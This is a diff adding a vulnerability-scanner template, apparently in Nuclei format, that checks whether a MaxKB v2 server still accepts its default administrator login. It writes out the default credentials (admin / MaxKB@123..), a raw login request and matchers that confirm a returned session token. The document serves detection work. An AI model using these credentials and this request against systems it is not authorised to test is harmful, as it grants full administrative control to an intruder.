@@ -1,0 +1,55 @@
+id: maxkb-default-login
+name: MaxKB - Default Login
+author: s4e-io
+severity: high
+description: MaxKB v2 creates the built-in administrator account admin with the default password MaxKB@123.. on first start, and the password remains valid until it is changed. An attacker who logs in with these credentials gains full administrative control over the knowledge bases, LLM model providers, applications and user accounts.
+tags:
+- maxkb
+- 1panel
+- default-login
+- vuln
+- nuclei
+references:
+- https://github.com/1Panel-dev/MaxKB/blob/v2.10.8-lts/README.md
+- https://github.com/1Panel-dev/MaxKB/blob/v2.10.8-lts/apps/users/migrations/0001_initial.py
+info:
+  cwe-id: CWE-522
+  cvss-score: 8.3
+  cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:L/I:L/A:L
+  imported-from: nuclei
+  limitations: Every step is sent even when an earlier one did not match; it is reported only when all of them did.
+requests:
+- method: GET
+  path:
+  - /admin/
+  redirects: false
+- raw:
+  - 'POST /admin/api/user/login HTTP/1.1
+
+    Host: {{Host}}
+
+    Content-Type: application/json
+
+
+    {"username":"{{username}}","password":"{{password}}"}'
+  attack: pitchfork
+  payloads:
+    username:
+    - admin
+    password:
+    - MaxKB@123..
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: dsl
+    condition: and
+    dsl:
+    - status_code == 200
+    - contains(content_type, "application/json")
+    - regex("\"code\"\\s*:\\s*200\\s*,", body)
+    - regex("\"token\"\\s*:\\s*\"[^\"]{20,}\"", body)
+    - contains(header, "mk_file_auth=")
+  - type: dsl
+    condition: and
+    dsl:
+    - ((status_code_1 == 200) && contains(body_1, "<title>MaxKB</title>"))
